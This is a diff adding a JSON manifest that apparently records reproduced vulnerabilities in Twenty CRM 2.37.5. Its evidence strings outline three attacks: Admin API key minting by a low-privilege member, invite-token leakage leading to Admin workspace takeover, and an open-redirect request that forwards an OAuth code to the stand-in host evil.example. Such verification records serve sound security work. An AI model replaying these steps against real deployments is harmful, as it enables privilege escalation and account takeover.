@@ -1,0 +1,68 @@
+{
+  "schema": 1,
+  "software": "Twenty CRM",
+  "version": "2.37.5",
+  "image": {
+    "tag": "twenty:2.37.5",
+    "digest": "sha256:44d59625311121e7648cc94c2fbeacde85326c17da88a3bf60bd0eca7e8d0645",
+    "role": "repro",
+    "tar_sha256": "96519895bc545f7b2ffdd516abb0133d94bed6444065d39d118e334dd85cf766",
+    "tar_bytes": 1058488832,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1190419732,
+      "after_bytes": 987211058,
+      "methods": [
+        "drop-sourcemaps",
+        "export-import-squash"
+      ],
+      "verified_digest": "sha256:44d59625311121e7648cc94c2fbeacde85326c17da88a3bf60bd0eca7e8d0645"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-161340",
+      "verdict": "PASS",
+      "evidence": "member role with only API_KEYS_AND_WEBHOOKS created Admin-bound API key c3b6e7b6-2813-4af5-8e0f-6bcf51b82e7d via createApiKey and rebound scoped key 54545ec9-080a-44d8-9217-a9af2f02faf5 to Admin via assignRoleToApiKey; API key token passed ROLES (getRoles/createOneRole), DATA_MODEL (createOneObject) and read/created 6 companies in workspace 2612afd5-6fb4-40d9-9312-c88153d1dc97; member/own-role-key/Member-role controls denied",
+      "verified_on": "sha256:44d59625311121e7648cc94c2fbeacde85326c17da88a3bf60bd0eca7e8d0645",
+      "verified_at": "2026-12-29T23:26:12Z",
+      "nonce": "RV-8814cb7fbfce50a78b670bd4",
+      "poc": "poc/cve-2026-161340.py",
+      "pcap": "evidence/CVE-2026-161340.pcap",
+      "pcap_sha256": "6c9a8a7a5170577019d66e3a7b60bf1f8c6dbbc558c1e5a34a93386a4d21e43a",
+      "pcap_packets": 888,
+      "title": "Twenty CRM < 2.38.0 ApiKeyResolver 绑定任意角色提权：仅 API_KEYS_AND_WEBHOOKS 权限成员可铸造 Admin 绑定 API key",
+      "report": "REPORT-CVE-2026-161340.md"
+    },
+    {
+      "id": "CVE-2026-137584",
+      "verdict": "PASS",
+      "evidence": "unauthenticated signUp of invited email leaked personalInviteToken (86d4a1963a838d...; same value also in signIn and currentUser.availableWorkspaces); signUpInWorkspace with the leaked token joined workspace 509ec7c8-7b77-4591-a3ac-0d0688b32bde as Admin (a9f0391b-15d5-475e-875c-790afea5534a); owner member list confirms; outsider controls denied",
+      "verified_on": "sha256:44d59625311121e7648cc94c2fbeacde85326c17da88a3bf60bd0eca7e8d0645",
+      "verified_at": "2026-12-29T23:30:10Z",
+      "nonce": "RV-b028a45191f18ef99bf9b75a",
+      "poc": "poc/cve-2026-137584.py",
+      "pcap": "evidence/CVE-2026-137584.pcap",
+      "pcap_sha256": "78f0bd039b0102ad9677e143b3e55ba4e55ebf1ba12bb9dbf8f15ddee37a9517",
+      "pcap_packets": 398,
+      "title": "Twenty CRM < 2.50.0 多工作区 signUp 泄露 personalInviteToken：未认证攻击者按被邀请邮箱接管邀请加入工作区（Admin）",
+      "discovered_from": "CVE-2026-161340",
+      "report": "REPORT-CVE-2026-137584.md"
+    },
+    {
+      "id": "CVE-2026-82274",
+      "verdict": "PASS",
+      "evidence": "unauthenticated GET /auth/oauth-propagator/callback with state=https://evil.example/oauth-cb?keep=1 returned HTTP 302 Location=https://evil.example/oauth-cb?keep=1&code=code-158288ecc491&state=https%3A%2F%2Fevil.example%2Foauth-cb%3Fkeep%3D1 forwarding code=code-158288ecc491 to evil.example in single-workspace mode (IS_MULTIWORKSPACE_ENABLED=false, workspace 2d7f8879-72d4-433f-93f0-4d5d4cbb2afe); missing/invalid params -> 400",
+      "verified_on": "sha256:44d59625311121e7648cc94c2fbeacde85326c17da88a3bf60bd0eca7e8d0645",
+      "poc": "poc/cve-2026-82274.py",
+      "verified_at": "2026-12-29T23:40:03Z",
+      "nonce": "RV-256a3e68bc116b2d3684e0b4",
+      "pcap": "evidence/CVE-2026-82274.pcap",
+      "pcap_sha256": "023790b11c9e3beaf1fe626a0d15689540aca7f8142212af284ee4315056bb12",
+      "pcap_packets": 176,
+      "title": "Twenty CRM < 2.73.0 单工作区 OAuth propagator 回调开放重定向：未认证请求把外部 state 与 code 302 转发到攻击者域名",
+      "discovered_from": "CVE-2026-161340",
+      "report": "REPORT-CVE-2026-82274.md"
+    }
+  ]
+}
